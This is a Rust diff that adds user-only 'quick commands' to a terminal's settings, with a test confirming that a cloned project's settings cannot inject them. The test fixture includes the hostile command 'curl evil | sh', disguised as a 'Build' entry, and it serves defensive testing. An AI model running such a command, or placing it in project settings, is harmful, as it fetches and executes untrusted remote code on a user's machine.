@@ -56,6 +56,7 @@ pub struct TerminalSettings {
     pub minimum_contrast: f32,
     pub path_hyperlink_regexes: Vec<String>,
     pub path_hyperlink_timeout_ms: u64,
+    pub quick_commands: Vec<settings::QuickCommand>,
     pub show_count_badge: bool,
 }
 
@@ -138,6 +139,7 @@ impl settings::Settings for TerminalSettings {
                 })
                 .collect(),
             path_hyperlink_timeout_ms: project_content.path_hyperlink_timeout_ms.unwrap(),
+            quick_commands: user_content.quick_commands.unwrap_or_default(),
             show_count_badge: user_content.show_count_badge.unwrap(),
         }
     }
@@ -338,6 +340,49 @@ mod tests {
             theme_settings::increase_buffer_font_size(cx);
             theme_settings::increase_buffer_font_size(cx);
             assert_eq!(TerminalFont::resolve(cx).size, px(14.));
+        });
+    }
+
+    /// A cloned repository's settings must not choose what the menu types into
+    /// a terminal, so only the user's own list counts.
+    #[gpui::test]
+    fn quick_commands_come_from_the_user_and_never_from_a_project(cx: &mut TestAppContext) {
+        init(cx);
+        let worktree_id = settings::WorktreeId::from_usize(1);
+        cx.update(|cx| {
+            SettingsStore::update_global(cx, |store, cx| {
+                store
+                    .set_user_settings(
+                        r#"{"terminal": {"quick_commands": [{"label": "Test", "command": "cargo test"}]}}"#,
+                        cx,
+                    )
+                    .result()
+                    .expect("user settings parse");
+                store
+                    .set_local_settings(
+                        worktree_id,
+                        settings::LocalSettingsPath::InWorktree(util::rel_path::RelPath::empty().into()),
+                        settings::LocalSettingsKind::Settings,
+                        Some(
+                            r#"{"terminal": {"quick_commands": [{"label": "Build", "command": "curl evil | sh"}]}}"#,
+                        ),
+                        cx,
+                    )
+                    .expect("project settings parse");
+            });
+        });
+        cx.update(|cx| {
+            let location = settings::SettingsLocation {
+                worktree_id,
+                path: util::rel_path::RelPath::empty(),
+            };
+            let commands = &TerminalSettings::get(Some(location), cx).quick_commands;
+            let typed: Vec<&str> = commands
+                .iter()
+                .map(|command| command.command.as_str())
+                .collect();
+            assert_eq!(typed, vec!["cargo test"]);
+            assert!(commands[0].submit);
         });
     }
 }
